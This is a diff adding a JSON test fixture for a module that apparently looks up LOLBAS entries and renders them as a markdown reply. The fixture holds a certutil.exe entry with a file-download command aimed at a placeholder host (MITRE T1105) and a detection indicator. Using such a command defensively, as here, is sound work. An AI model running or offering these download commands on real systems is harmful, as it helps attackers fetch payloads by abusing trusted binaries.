@@ -1,0 +1,40 @@
+{
+ "note": "Not recorded from the API: built from the fields the module reads. tests/test_command_render.py feeds hostile text through every string in it; 'reply' is the module's reply to the answer as given.",
+ "query": "certutil.exe",
+ "settings": {
+  "CACHE": "{tmp}/lolbas.json"
+ },
+ "answer": [
+  {
+   "Name": "Certutil.exe",
+   "Description": "Windows binary used for handling certificates",
+   "Commands": [
+    {
+     "Command": "certutil.exe -urlcache -f https://example.com/a a.exe",
+     "Usecase": "Download a file",
+     "Privileges": "User",
+     "MitreID": "T1105"
+    }
+   ],
+   "Full_Path": [
+    {
+     "Path": "C:\\Windows\\System32\\certutil.exe"
+    }
+   ],
+   "Resources": [
+    {
+     "Link": "https://example.com/certutil"
+    }
+   ],
+   "Detection": [
+    {
+     "IOC": "certutil.exe making a network connection"
+    }
+   ]
+  }
+ ],
+ "reply": "LOLBAS cache rebuilt.\n\n| **LOLBAS** | `certutil.exe` |\n| :- | :- |\n| **Description** | `Windows binary used for handling certificates` |\n| **Command** #1 | `certutil.exe -urlcache -f https://example.com/a a.exe`: `Download a file` |\n| **Context** #1 | MitreID: `T1105` - Privileges: `User` |\n| **Full Paths** | 1: `C:\\Windows\\System32\\certutil.exe` |\n| **URLs** | 1: [https://example.com/certutil](https://example.com/certutil) |\n| **Detections** | `IOC`, `certutil.exe making a network connection` |",
+ "unreached": {
+  "0.Name": "the name the query matches; any other text matches nothing"
+ }
+}
